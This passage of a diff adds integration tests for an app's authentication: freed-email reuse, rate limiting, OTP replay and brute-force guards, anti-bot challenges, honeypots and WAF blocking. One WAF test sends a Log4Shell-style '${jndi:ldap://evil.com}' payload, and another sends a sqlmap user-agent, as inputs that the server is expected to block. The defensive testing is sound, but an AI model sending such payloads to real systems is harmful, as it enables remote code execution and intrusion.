+          excludeUserId: cycleSubAcct.id,
+          excludeUsername: cycleSubAcct.username,
+        });
+
+      expect(subAvail.status).toBe(200);
+      expect(subAvail.body.emailTaken).toBe(false);
+
+      // Verify sub-account from Accounts List with OTP
+      await request(server).post('/api/test/reset');
+      const sendSubOtp = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({
+          email: cycleSubAcct.email,
+          userId: cycleSubAcct.id,
+          username: cycleSubAcct.username,
+        });
+
+      expect(sendSubOtp.status).toBe(200);
+      const subOtp = await fetchTestOtp(cycleSubAcct.email, sendSubOtp.body?.code);
+      expect(subOtp).toBeTruthy();
+
+      const confSub = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({
+          email: cycleSubAcct.email,
+          userId: cycleSubAcct.id,
+          otp: subOtp,
+        });
+
+      expect(confSub.status).toBe(200);
+      expect(confSub.body.success).toBe(true);
+      expect(confSub.body.user?.emailVerified).toBe(true);
+    });
+
+    // =========================================================================
+    // 10.B. Symmetrical Freed Email Re-use Across All Origins Matrix
+    // Permutation 1: New Reg ➔ Accounts List Sub-Account
+    // Permutation 2: Accounts List Sub-Account ➔ New Reg
+    // Permutation 3: Accounts List Sub-Account ➔ Another Accounts List Sub-Account
+    // Permutation 4: New Reg ➔ Another New Reg
+    // =========================================================================
+    describe('10.B. Symmetrical Freed Email Re-use Across All Origins Matrix', () => {
+      const matrixTs = Date.now();
+
+      it('Permutation 1: New Reg changes email ➔ freed old email is accepted in Accounts List Sub-Account without rejection', async () => {
+        await request(server).post('/api/test/reset');
+
+        const p1OldEmail = `p1_old_${matrixTs}@fairshare-test.org`;
+        const p1NewEmail = `p1_new_${matrixTs}@fairshare-test.org`;
+        const p1User = {
+          username: `p1_reg_${matrixTs.toString().slice(-6)}`,
+          email: p1OldEmail,
+          password: 'PassP1#2026!Str0ng',
+          name: 'P1 Reg User',
+        };
+
+        // 1. Register main user with p1OldEmail
+        const regRes = await request(server).post('/api/auth/register-init').send(p1User);
+        expect([200, 201]).toContain(regRes.status);
+        const p1UserId = regRes.body.user.id;
+
+        // 2. Change email of P1 user to p1NewEmail
+        const sendOtpRes = await request(server).post('/api/auth/send-email-change-otp').send({
+          userId: p1UserId,
+          currentEmail: p1OldEmail,
+          newEmail: p1NewEmail,
+          username: p1User.username,
+          isUnverified: true,
+        });
+        expect(sendOtpRes.status).toBe(200);
+        const otpCode = sendOtpRes.body?.code || (await fetchTestOtp(p1NewEmail)) || (await fetchTestOtp(p1OldEmail));
+        expect(otpCode).toBeTruthy();
+
+        const verifyRes = await request(server).post('/api/auth/verify-email-change').send({
+          userId: p1UserId,
+          otp: otpCode,
+          currentEmail: p1OldEmail,
+          newEmail: p1NewEmail,
+          username: p1User.username,
+        });
+        expect(verifyRes.status).toBe(200);
+        expect(verifyRes.body.success).toBe(true);
+
+        // 3. Confirm p1OldEmail is freed in check-availability
+        const availCheck = await request(server).post('/api/auth/check-availability').send({
+          email: p1OldEmail,
+        });
+        expect(availCheck.status).toBe(200);
+        expect(availCheck.body.emailTaken).toBe(false);
+
+        // 4. Create an account in the Accounts List using the exact freed p1OldEmail
+        const subAccP1 = {
+          id: `acc_sub_p1_${matrixTs}`,
+          name: 'Sub From Freed Email',
+          username: `sub_p1_${matrixTs.toString().slice(-6)}`,
+          email: p1OldEmail,
+          password: 'SubPass#2026!P1',
+          mode: 'OFFLINE' as const,
+        };
+
+        const syncRes = await request(server).post('/api/sync/accounts').send({
+          userId: `owner_p1_${matrixTs}`,
+          accounts: [subAccP1],
+        });
+        expect(syncRes.status).toBe(200);
+
+        // 5. Verify the sub-account can complete verification and login with p1OldEmail without conflict
+        await request(server).post('/api/test/reset');
+        const sendSubOtp = await request(server).post('/api/auth/send-verification-otp').send({
+          email: p1OldEmail,
+          userId: subAccP1.id,
+          username: subAccP1.username,
+        });
+        expect(sendSubOtp.status).toBe(200);
+        const subOtpCode = sendSubOtp.body?.code || (await fetchTestOtp(p1OldEmail));
+        expect(subOtpCode).toBeTruthy();
+
+        const confSubOtp = await request(server).post('/api/auth/confirm-verify-email-otp').send({
+          email: p1OldEmail,
+          userId: subAccP1.id,
+          otp: subOtpCode,
+        });
+        expect(confSubOtp.status).toBe(200);
+        expect(confSubOtp.body.success).toBe(true);
+
+        const loginSub = await request(server).post('/api/auth/login').send({
+          identifier: p1OldEmail,
+          password: subAccP1.password,
+        });
+        expect(loginSub.status).toBe(200);
+        expect(loginSub.body.user.email).toBe(p1OldEmail);
+      });
+
+      it('Permutation 2: Accounts List Sub-Account changes email ➔ freed old email is accepted in New Reg without rejection', async () => {
+        await request(server).post('/api/test/reset');
+
+        const p2OldEmail = `p2_old_${matrixTs}@fairshare-test.org`;
+        const p2NewEmail = `p2_new_${matrixTs}@fairshare-test.org`;
+        const subAccP2 = {
+          id: `acc_sub_p2_${matrixTs}`,
+          name: 'Sub P2 Original',
+          username: `sub_p2_${matrixTs.toString().slice(-6)}`,
+          email: p2OldEmail,
+          password: 'SubPass#2026!P2',
+          mode: 'OFFLINE' as const,
+        };
+
+        // 1. Create sub-account in Accounts List
+        const syncSub = await request(server).post('/api/sync/accounts').send({
+          userId: `owner_p2_${matrixTs}`,
+          accounts: [subAccP2],
+        });
+        expect(syncSub.status).toBe(200);
+
+        // 2. Change sub-account email to p2NewEmail
+        const sendOtpRes = await request(server).post('/api/auth/send-email-change-otp').send({
+          userId: subAccP2.id,
+          currentEmail: p2OldEmail,
+          newEmail: p2NewEmail,
+          username: subAccP2.username,
+          isUnverified: true,
+        });
+        expect(sendOtpRes.status).toBe(200);
+        const otpCode = sendOtpRes.body?.code || (await fetchTestOtp(p2NewEmail)) || (await fetchTestOtp(p2OldEmail));
+        expect(otpCode).toBeTruthy();
+
+        const verifyRes = await request(server).post('/api/auth/verify-email-change').send({
+          userId: subAccP2.id,
+          otp: otpCode,
+          currentEmail: p2OldEmail,
+          newEmail: p2NewEmail,
+          username: subAccP2.username,
+        });
+        expect(verifyRes.status).toBe(200);
+        expect(verifyRes.body.success).toBe(true);
+
+        // 3. Confirm p2OldEmail is freed in check-availability
+        const availCheck = await request(server).post('/api/auth/check-availability').send({
+          email: p2OldEmail,
+        });
+        expect(availCheck.status).toBe(200);
+        expect(availCheck.body.emailTaken).toBe(false);
+
+        // 4. Register a brand new main user from New Registration using p2OldEmail
+        const newRegUserP2 = {
+          username: `reg_p2_${matrixTs.toString().slice(-6)}`,
+          email: p2OldEmail,
+          password: 'RegPass#2026!P2',
+          name: 'New Reg Using Freed Sub Email',
+        };
+        const regRes = await request(server).post('/api/auth/register-init').send(newRegUserP2);
+        expect([200, 201]).toContain(regRes.status);
+        expect(regRes.body.success).toBe(true);
+        expect(regRes.body.user.email).toBe(p2OldEmail);
+
+        // 5. Verify the new user can log in with p2OldEmail
+        const loginNewReg = await request(server).post('/api/auth/login').send({
+          identifier: p2OldEmail,
+          password: newRegUserP2.password,
+        });
+        expect(loginNewReg.status).toBe(200);
+        expect(loginNewReg.body.user.email).toBe(p2OldEmail);
+      });
+
+      it('Permutation 3: Accounts List Sub-Account changes email ➔ freed old email is accepted in another Accounts List Sub-Account', async () => {
+        await request(server).post('/api/test/reset');
+
+        const p3OldEmail = `p3_old_${matrixTs}@fairshare-test.org`;
+        const p3NewEmail = `p3_new_${matrixTs}@fairshare-test.org`;
+        const subAccP3A = {
+          id: `acc_sub_p3a_${matrixTs}`,
+          name: 'Sub P3A First',
+          username: `sub_p3a_${matrixTs.toString().slice(-6)}`,
+          email: p3OldEmail,
+          password: 'SubPass#2026!P3A',
+          mode: 'OFFLINE' as const,
+        };
+
+        // 1. Create sub-account P3A
+        await request(server).post('/api/sync/accounts').send({
+          userId: `owner_p3_${matrixTs}`,
+          accounts: [subAccP3A],
+        });
+
+        // 2. Change sub-account P3A email to p3NewEmail
+        const sendOtpRes = await request(server).post('/api/auth/send-email-change-otp').send({
+          userId: subAccP3A.id,
+          currentEmail: p3OldEmail,
+          newEmail: p3NewEmail,
+          username: subAccP3A.username,
+          isUnverified: true,
+        });
+        expect(sendOtpRes.status).toBe(200);
+        const otpCode = sendOtpRes.body?.code || (await fetchTestOtp(p3NewEmail)) || (await fetchTestOtp(p3OldEmail));
+        expect(otpCode).toBeTruthy();
+
+        const verifyRes = await request(server).post('/api/auth/verify-email-change').send({
+          userId: subAccP3A.id,
+          otp: otpCode,
+          currentEmail: p3OldEmail,
+          newEmail: p3NewEmail,
+          username: subAccP3A.username,
+        });
+        expect(verifyRes.status).toBe(200);
+        expect(verifyRes.body.success).toBe(true);
+
+        // 3. Confirm p3OldEmail is freed
+        const availCheck = await request(server).post('/api/auth/check-availability').send({
+          email: p3OldEmail,
+        });
+        expect(availCheck.status).toBe(200);
+        expect(availCheck.body.emailTaken).toBe(false);
+
+        // 4. Create another sub-account P3B (different owner or same) using p3OldEmail
+        const subAccP3B = {
+          id: `acc_sub_p3b_${matrixTs}`,
+          name: 'Sub P3B Second',
+          username: `sub_p3b_${matrixTs.toString().slice(-6)}`,
+          email: p3OldEmail,
+          password: 'SubPass#2026!P3B',
+          mode: 'OFFLINE' as const,
+        };
+
+        const syncResB = await request(server).post('/api/sync/accounts').send({
+          userId: `owner_p3b_${matrixTs}`,
+          accounts: [subAccP3B],
+        });
+        expect(syncResB.status).toBe(200);
+
+        // 5. Verify Sub P3B can verify OTP and log in with p3OldEmail
+        await request(server).post('/api/test/reset');
+        const sendSubOtp = await request(server).post('/api/auth/send-verification-otp').send({
+          email: p3OldEmail,
+          userId: subAccP3B.id,
+          username: subAccP3B.username,
+        });
+        expect(sendSubOtp.status).toBe(200);
+        const subOtpCode = sendSubOtp.body?.code || (await fetchTestOtp(p3OldEmail));
+        expect(subOtpCode).toBeTruthy();
+
+        const confSubOtp = await request(server).post('/api/auth/confirm-verify-email-otp').send({
+          email: p3OldEmail,
+          userId: subAccP3B.id,
+          otp: subOtpCode,
+        });
+        expect(confSubOtp.status).toBe(200);
+        expect(confSubOtp.body.success).toBe(true);
+
+        const loginSubB = await request(server).post('/api/auth/login').send({
+          identifier: p3OldEmail,
+          password: subAccP3B.password,
+        });
+        expect(loginSubB.status).toBe(200);
+        expect(loginSubB.body.user.email).toBe(p3OldEmail);
+      });
+
+      it('Permutation 4: New Reg changes email ➔ freed old email is accepted in another New Reg account', async () => {
+        await request(server).post('/api/test/reset');
+
+        const p4OldEmail = `p4_old_${matrixTs}@fairshare-test.org`;
+        const p4NewEmail = `p4_new_${matrixTs}@fairshare-test.org`;
+        const userP4A = {
+          username: `p4a_reg_${matrixTs.toString().slice(-6)}`,
+          email: p4OldEmail,
+          password: 'PassP4A#2026!Str0ng',
+          name: 'P4A Reg User',
+        };
+
+        // 1. Register User P4A
+        const regA = await request(server).post('/api/auth/register-init').send(userP4A);
+        expect([200, 201]).toContain(regA.status);
+        const p4AUserId = regA.body.user.id;
+
+        // 2. Change email of User P4A to p4NewEmail
+        const sendOtpRes = await request(server).post('/api/auth/send-email-change-otp').send({
+          userId: p4AUserId,
+          currentEmail: p4OldEmail,
+          newEmail: p4NewEmail,
+          username: userP4A.username,
+          isUnverified: true,
+        });
+        expect(sendOtpRes.status).toBe(200);
+        const otpCode = sendOtpRes.body?.code || (await fetchTestOtp(p4NewEmail)) || (await fetchTestOtp(p4OldEmail));
+        expect(otpCode).toBeTruthy();
+
+        const verifyRes = await request(server).post('/api/auth/verify-email-change').send({
+          userId: p4AUserId,
+          otp: otpCode,
+          currentEmail: p4OldEmail,
+          newEmail: p4NewEmail,
+          username: userP4A.username,
+        });
+        expect(verifyRes.status).toBe(200);
+        expect(verifyRes.body.success).toBe(true);
+
+        // 3. Confirm p4OldEmail is freed
+        const availCheck = await request(server).post('/api/auth/check-availability').send({
+          email: p4OldEmail,
+        });
+        expect(availCheck.status).toBe(200);
+        expect(availCheck.body.emailTaken).toBe(false);
+
+        // 4. Register another User P4B from New Registration with p4OldEmail
+        const userP4B = {
+          username: `p4b_reg_${matrixTs.toString().slice(-6)}`,
+          email: p4OldEmail,
+          password: 'PassP4B#2026!Str0ng',
+          name: 'P4B Reg User Using Freed Email',
+        };
+        const regB = await request(server).post('/api/auth/register-init').send(userP4B);
+        expect([200, 201]).toContain(regB.status);
+        expect(regB.body.success).toBe(true);
+        expect(regB.body.user.email).toBe(p4OldEmail);
+
+        // 5. Verify User P4B can log in with p4OldEmail
+        const loginP4B = await request(server).post('/api/auth/login').send({
+          identifier: p4OldEmail,
+          password: userP4B.password,
+        });
+        expect(loginP4B.status).toBe(200);
+        expect(loginP4B.body.user.email).toBe(p4OldEmail);
+      });
+    });
+  });
+
+  // =========================================================================
+  // 11. Advanced Security & Attack Prevention (Replay, Brute-Force, Token Revocation, Case Sensitivity)
+  // =========================================================================
+  describe('11. Advanced Security & Attack Prevention', () => {
+    it('strictly enforces password case-sensitivity during login (rejects lowercase variations)', async () => {
+      // testUserA has password 'Password123!' with uppercase 'P'
+      const lowercaseAttempt = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.username,
+          password: 'password123!', // lowercase 'p'
+        });
+
+      expect([401, 400]).toContain(lowercaseAttempt.status);
+      expect(lowercaseAttempt.body.success).toBe(false);
+
+      // Correct case succeeds
+      const correctAttempt = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.username,
+          password: 'Password123!',
+        });
+
+      expect(correctAttempt.status).toBe(200);
+      expect(correctAttempt.body.success).toBe(true);
+    });
+
+    it('enforces IP-based rate limiting on repeated failed logins (HTTP 429) without locking legitimate user out', async () => {
+      const victimUser = `bf_user_${Date.now()}`;
+      const victimEmail = `${victimUser}@example.com`;
+      const attackerIp = '198.51.100.42';
+      const legitimateIp = '203.0.113.88';
+
+      // Register victim user
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: victimUser,
+          email: victimEmail,
+          password: 'CorrectPass999!',
+          name: 'Brute Force Victim',
+        });
+      expect([200, 201]).toContain(reg.status);
+
+      // Attacker attempts 5 wrong passwords consecutively from their IP
+      for (let i = 0; i < 5; i++) {
+        const failRes = await request(server)
+          .post('/api/auth/login')
+          .set('X-Forwarded-For', attackerIp)
+          .send({
+            identifier: victimUser,
+            password: `WrongPassword_${i}`,
+          });
+        expect([401, 429]).toContain(failRes.status);
+      }
+
+      // 6th attempt from the attacker's IP is throttled with HTTP 429
+      const lockedAttempt = await request(server)
+        .post('/api/auth/login')
+        .set('X-Forwarded-For', attackerIp)
+        .send({
+          identifier: victimUser,
+          password: 'WrongPassword_6',
+        });
+
+      expect(lockedAttempt.status).toBe(429);
+      expect(lockedAttempt.body.locked).toBe(true);
+
+      // The legitimate account owner on their IP is NOT locked out and can log in with their correct password!
+      const ownerAttempt = await request(server)
+        .post('/api/auth/login')
+        .set('X-Forwarded-For', legitimateIp)
+        .send({
+          identifier: victimUser,
+          password: 'CorrectPass999!',
+        });
+
+      expect(ownerAttempt.status).toBe(200);
+      expect(ownerAttempt.body.success).toBe(true);
+      expect(ownerAttempt.body.user?.username).toBe(victimUser);
+
+      // Reset test rate limits
+      await request(server).post('/api/test/reset');
+    });
+
+    it('invalidates existing session tokens when user changes password (Token Revocation)', async () => {
+      const uRevoke = `tok_rev_${Date.now()}`;
+      const eRevoke = `${uRevoke}@example.com`;
+      const passOriginal = 'OriginalPass123!';
+      const passNew = 'NewlyUpdatedPass456!';
+
+      // Register user and get initial session token
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uRevoke,
+          email: eRevoke,
+          password: passOriginal,
+          name: 'Session Revocation User',
+        });
+      expect([200, 201]).toContain(reg.status);
+      const userObj = reg.body.user;
+      const originalToken = reg.body.token || `tok_${userObj.id}_${Date.now() - 5000}`;
+
+      // Verify token is valid initially
+      const check1 = await request(server)
+        .post('/api/auth/validate-session')
+        .set('Authorization', `Bearer ${originalToken}`)
+        .send({ token: originalToken });
+
+      expect(check1.status).toBe(200);
+      expect(check1.body.valid).toBe(true);
+
+      // Change password
+      const changeRes = await request(server)
+        .post('/api/auth/change-password')
+        .send({
+          userId: userObj.id,
+          username: uRevoke,
+          email: eRevoke,
+          oldPassword: passOriginal,
+          newPassword: passNew,
+          confirmPassword: passNew,
+        });
+
+      expect(changeRes.status).toBe(200);
+      expect(changeRes.body.success).toBe(true);
+
+      // Original token must now be REVOKED (HTTP 401)
+      const check2 = await request(server)
+        .post('/api/auth/validate-session')
+        .set('Authorization', `Bearer ${originalToken}`)
+        .send({ token: originalToken });
+
+      expect(check2.status).toBe(401);
+      expect(check2.body.sessionRevoked).toBe(true);
+    });
+
+    it('prevents OTP replay attack (already used OTP cannot be reused)', async () => {
+      const uReplay = `replay_${Date.now()}`;
+      const eReplay = `${uReplay}@example.com`;
+
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uReplay,
+          email: eReplay,
+          password: 'SafePass123!',
+          name: 'Replay User',
+        });
+      const userId = reg.body.user?.id;
+
+      // Request OTP
+      await request(server).post('/api/test/reset');
+      const sendRes = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: eReplay, userId });
+      const otpCode = await fetchTestOtp(eReplay, sendRes.body?.code);
+      expect(otpCode).toBeTruthy();
+
+      // First use: succeeds
+      const firstUse = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: eReplay, userId, otp: otpCode });
+      expect(firstUse.status).toBe(200);
+      expect(firstUse.body.success).toBe(true);
+
+      // Second use of the exact same OTP (Replay attack): MUST FAIL
+      const secondUse = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: eReplay, userId, otp: otpCode });
+      expect([400, 404]).toContain(secondUse.status);
+      expect(secondUse.body.success).toBe(false);
+    });
+
+    it('invalidates pending OTP after 5 consecutive incorrect attempts (Brute-Force Guard)', async () => {
+      const uBrute = `otp_bf_${Date.now()}`;
+      const eBrute = `${uBrute}@example.com`;
+
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uBrute,
+          email: eBrute,
+          password: 'SafePass123!',
+          name: 'OTP Brute Force User',
+        });
+      const userId = reg.body.user?.id;
+
+      // Request OTP
+      await request(server).post('/api/test/reset');
+      const sendRes = await request(server)
+        .post('/api/auth/send-verification-otp')
+        .send({ email: eBrute, userId });
+      const correctOtp = await fetchTestOtp(eBrute, sendRes.body?.code);
+      expect(correctOtp).toBeTruthy();
+
+      // Send 5 incorrect OTP attempts
+      for (let i = 0; i < 5; i++) {
+        const fail = await request(server)
+          .post('/api/auth/confirm-verify-email-otp')
+          .send({ email: eBrute, userId, otp: '000000' });
+        expect(fail.status).toBe(400);
+      }
+
+      // Now even sending the CORRECT OTP must be rejected because code is exhausted!
+      const finalAttempt = await request(server)
+        .post('/api/auth/confirm-verify-email-otp')
+        .send({ email: eBrute, userId, otp: correctOtp });
+      expect(finalAttempt.status).toBe(400);
+      expect(finalAttempt.body.success).toBe(false);
+    });
+
+    it('rejects changing email to a canonical alias of the user current email (Self-Change Rejection)', async () => {
+      const uCanon = `canon_self_${Date.now()}`;
+      const eCanon = `self.fairshare.${Date.now()}@gmail.com`;
+
+      // Register and verify
+      const reg = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: uCanon,
+          email: eCanon,
+          password: 'SafePass123!',
+          name: 'Canon Self User',
+        });
+      const userId = reg.body.user?.id;
+
+      // Try changing to a plus-alias or dot-alias of the same inbox
+      const aliasEmail = eCanon.replace('@gmail.com', '+work@gmail.com');
+      const aliasChange = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .send({
+          userId,
+          currentEmail: eCanon,
+          newEmail: aliasEmail,
+        });
+
+      expect([400, 409]).toContain(aliasChange.status);
+      expect(aliasChange.body.success).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 12. In-App Randomized Anti-Bot Challenge ("أنا لست روبوتًا")
+  // =========================================================================
+  describe('12. In-App Randomized Anti-Bot Challenge', () => {
+    it('generates a randomized mathematical security challenge via /api/auth/bot-challenge', async () => {
+      const res = await request(server).get('/api/auth/bot-challenge');
+      expect(res.status).toBe(200);
+      expect(res.body.success).toBe(true);
+      expect(res.body.challengeId).toBeTruthy();
+      expect(res.body.question).toBeTruthy();
+      expect(res.body.prompt).toBeTruthy();
+    });
+
+    it('rejects incorrect answers to the anti-bot challenge', async () => {
+      const chRes = await request(server).get('/api/auth/bot-challenge');
+      const chId = chRes.body.challengeId;
+
+      const wrongRes = await request(server)
+        .post('/api/auth/verify-bot-challenge')
+        .send({ challengeId: chId, answer: 99999 });
+
+      expect(wrongRes.status).toBe(400);
+      expect(wrongRes.body.success).toBe(false);
+    });
+
+    it('verifies correct answer, returns single-use token, and blocks replay', async () => {
+      const chRes = await request(server).get('/api/auth/bot-challenge');
+      const chId = chRes.body.challengeId;
+      const prompt = chRes.body.prompt; // e.g. "5 + 7"
+      const [n1, n2] = prompt.split('+').map((s: string) => Number(s.trim()));
+      const expectedAnswer = n1 + n2;
+
+      // Verify correct answer
+      const correctRes = await request(server)
+        .post('/api/auth/verify-bot-challenge')
+        .send({ challengeId: chId, answer: expectedAnswer });
+
+      expect(correctRes.status).toBe(200);
+      expect(correctRes.body.success).toBe(true);
+      expect(correctRes.body.verified).toBe(true);
+      expect(correctRes.body.token).toBeTruthy();
+
+      // Replay check: cannot solve the same challenge twice
+      const replayRes = await request(server)
+        .post('/api/auth/verify-bot-challenge')
+        .send({ challengeId: chId, answer: expectedAnswer });
+
+      expect(replayRes.status).toBe(400);
+      expect(replayRes.body.success).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 13. WAF & Unauthorized Bot Privilege Stripping Tests
+  // =========================================================================
+  describe('13. WAF & Unauthorized Bot Privilege Stripping Security Tests', () => {
+    it('blocks malicious scanner user-agents via WAF (HTTP 403)', async () => {
+      const res = await request(server)
+        .get('/api/ping')
+        .set('User-Agent', 'sqlmap/1.5.2#stable');
+      expect(res.status).toBe(403);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toContain('WAF');
+    });
+
+    it('blocks exploit injection payloads in request URL (HTTP 403)', async () => {
+      const res = await request(server)
+        .get('/api/ping?test=${jndi:ldap://evil.com}');
+      expect(res.status).toBe(403);
+      expect(res.body.success).toBe(false);
+      expect(res.body.error).toContain('WAF');
+    });
+
+    it('strictly rejects registration when test privileges are stripped (HTTP 403)', async () => {
+      const res = await request(server)
+        .post('/api/auth/register-init')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .set('User-Agent', 'UnauthorizedAutomatedBot/1.0')
+        .send({
+          username: `unauth_reg_${timestamp}`,
+          email: `unauth_reg_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Unauthorized Bot',
+        });
+      expect([403, 400]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+    });
+
+    it('strictly rejects account list creation when test privileges are stripped (HTTP 403)', async () => {
+      const res = await request(server)
+        .post('/api/auth/register-init')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .set('User-Agent', 'UnauthorizedAutomatedBot/1.0')
+        .send({
+          username: `unauth_sub_${timestamp}`,
+          email: `unauth_sub_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Unauthorized Sub Account',
+          id: `acc_sub_${timestamp}`,
+        });
+      expect([403, 400]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+    });
+
+    it('strictly rejects login when test privileges are stripped (HTTP 403)', async () => {
+      const res = await request(server)
+        .post('/api/auth/login')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .set('User-Agent', 'UnauthorizedAutomatedBot/1.0')
+        .send({
+          identifier: testUserA.username,
+          password: testUserA.password,
+        });
+      expect([403, 400]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+    });
+
+    it('strictly rejects password change when test privileges are stripped (HTTP 403)', async () => {
+      const res = await request(server)
+        .post('/api/auth/change-password')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .set('User-Agent', 'UnauthorizedAutomatedBot/1.0')
+        .send({
+          userId: testUserA.id,
+          username: testUserA.username,
+          oldPassword: testUserA.password,
+          newPassword: 'NewPassword123!',
+          confirmPassword: 'NewPassword123!',
+        });
+      expect([403, 400]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+    });
+
+    it('strictly rejects email change when test privileges are stripped (HTTP 403)', async () => {
+      const res = await request(server)
+        .post('/api/auth/send-email-change-otp')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .set('User-Agent', 'UnauthorizedAutomatedBot/1.0')
+        .send({
+          userId: testUserA.id,
+          newEmail: `new_hacked_${timestamp}@example.com`,
+        });
+      expect([403, 400]).toContain(res.status);
+      expect(res.body.success).toBe(false);
+    });
+  });
+
+  // =========================================================================
+  // 14. Advanced Registration & Verification Security Controls
+  // =========================================================================
+  describe('14. Advanced Registration & Verification Security Controls', () => {
+    // 1. Honeypot Trap
+    it('strictly triggers Honeypot Trap and returns HTTP 403 when fax_number is filled', async () => {
+      const res = await request(server)
+        .post('/api/auth/register-init')
+        .send({
+          username: `honey_${timestamp}`,
+          email: `honey_${timestamp}@example.com`,
+          password: 'Password123!',
+          name: 'Honeypot User',
+          fax_number: '+1-555-0199', // Bot filled invisible honeypot!
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.success).toBe(false);
+      expect(res.body.isBot).toBe(true);
+      expect(res.body.error).toContain('Honeypot');
+    });
+
+    it('strictly triggers Honeypot Trap and returns HTTP 403 during login when fax_number is filled', async () => {
+      const res = await request(server)
+        .post('/api/auth/login')
+        .send({
+          identifier: testUserA.username,
+          password: testUserA.password,
+          fax_number: 'automated_spam_bot_fax',
+        });
+      expect(res.status).toBe(403);
+      expect(res.body.success).toBe(false);
+      expect(res.body.isBot).toBe(true);
+    });
+
+    // 2. CAPTCHA Expiration & Single-Use
+    it('strictly rejects reuse of verified bot token (Single Use / Replay Attack Prevention)', async () => {
+      const chRes = await request(server).get('/api/auth/bot-challenge');
+      const chId = chRes.body.challengeId;
+      const [n1, n2] = chRes.body.prompt.split('+').map((s: string) => Number(s.trim()));
+      const expectedAnswer = n1 + n2;
+
+      // Solve challenge to get a genuine single-use verified token
+      const verRes = await request(server)
+        .post('/api/auth/verify-bot-challenge')
+        .send({ challengeId: chId, answer: expectedAnswer });
+      expect(verRes.status).toBe(200);
+      const verifiedToken = verRes.body.token;
+      expect(verifiedToken).toBeTruthy();
+
+      // First use with simulated bot check: passes with valid token
+      const uFirst = `first_tok_${Date.now()}`;
+      const reg1 = await request(server)
+        .post('/api/auth/register-init')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .send({
+          username: uFirst,
+          email: `${uFirst}@example.com`,
+          password: 'Password123!',
+          name: 'First Token User',
+          botToken: verifiedToken,
+        });
+      expect([200, 201]).toContain(reg1.status);
+      expect(reg1.body.success).toBe(true);
+
+      // Second use of the EXACT same token (Replay Attack): MUST be rejected with HTTP 403!
+      const uSecond = `second_tok_${Date.now()}`;
+      const reg2 = await request(server)
+        .post('/api/auth/register-init')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .send({
+          username: uSecond,
+          email: `${uSecond}@example.com`,
+          password: 'Password123!',
+          name: 'Second Token User',
+          botToken: verifiedToken, // Reused token!
+        });
+      expect(reg2.status).toBe(403);
+      expect(reg2.body.success).toBe(false);
+      expect(reg2.body.isBot).toBe(true);
+    });
+
+    it('strictly rejects bot token when expired (> 3 minutes)', async () => {
+      const chRes = await request(server).get('/api/auth/bot-challenge');
+      const chId = chRes.body.challengeId;
+      const [n1, n2] = chRes.body.prompt.split('+').map((s: string) => Number(s.trim()));
+      const expectedAnswer = n1 + n2;
+
+      const verRes = await request(server)
+        .post('/api/auth/verify-bot-challenge')
+        .send({ challengeId: chId, answer: expectedAnswer });
+      const verifiedToken = verRes.body.token;
+
+      // Expire the token via test helper
+      await request(server)
+        .post('/api/test/expire-bot-token')
+        .send({ token: verifiedToken });
+
+      // Attempt to register with expired token
+      const uExp = `exp_tok_${Date.now()}`;
+      const regExp = await request(server)
+        .post('/api/auth/register-init')
+        .set('x-simulate-unauthorized-bot', 'true')
+        .send({
+          username: uExp,
+          email: `${uExp}@example.com`,
+          password: 'Password123!',
+          name: 'Expired Token User',
+          botToken: verifiedToken,
+        });
+      expect(regExp.status).toBe(403);
+      expect(regExp.body.success).toBe(false);
+    });
+
+    // 3. Disposable Email Blocklist
+    it('strictly rejects registration with disposable email domains (tempmail, yopmail, mailinator)', async () => {
+      const disposableEmails = [
+        `bot_${Date.now()}@tempmail.com`,
+        `bot_${Date.now()}@yopmail.com`,
+        `bot_${Date.now()}@mailinator.com`,
+        `bot_${Date.now()}@10minutemail.com`,
+        `bot_${Date.now()}@guerrillamail.com`,
+        `bot_${Date.now()}@fakeinbox.com`,
+      ];
+
+      for (const email of disposableEmails) {
+        const u = `disp_${Math.random().toString(36).slice(2, 8)}`;
+        const res = await request(server)
+          .post('/api/auth/register-init')
+          .send({
+            username: u,
+            email,
+            password: 'Password123!',
+            name: 'Disposable User',
+          });
+        expect(res.status).toBe(400);
+        expect(res.body.success).toBe(false);
+        expect(res.body.error).toContain('المؤقت');
+      }
+    });
+
+    it('accepts registration with legitimate personal, educational, and institutional domains', async () => {
+      const legitimateEmails = [
+        `valid_${Date.now()}@gmail.com`,
+        `valid_${Date.now()}@outlook.com`,
+        `valid_${Date.now()}@yahoo.com`,
+        `valid_${Date.now()}@university.edu`,
+        `valid_${Date.now()}@company.org`,
+      ];
+
+      for (const email of legitimateEmails) {
+        const u = `legit_${Math.random().toString(36).slice(2, 8)}`;
+        const res = await request(server)
+          .post('/api/auth/register-init')
+          .send({
+            username: u,
+            email,
+            password: 'Password123!',
+            name: 'Legit User',
+          });
+        expect([200, 201]).toContain(res.status);
+        expect(res.body.success).toBe(true);
+      }
+    });
+
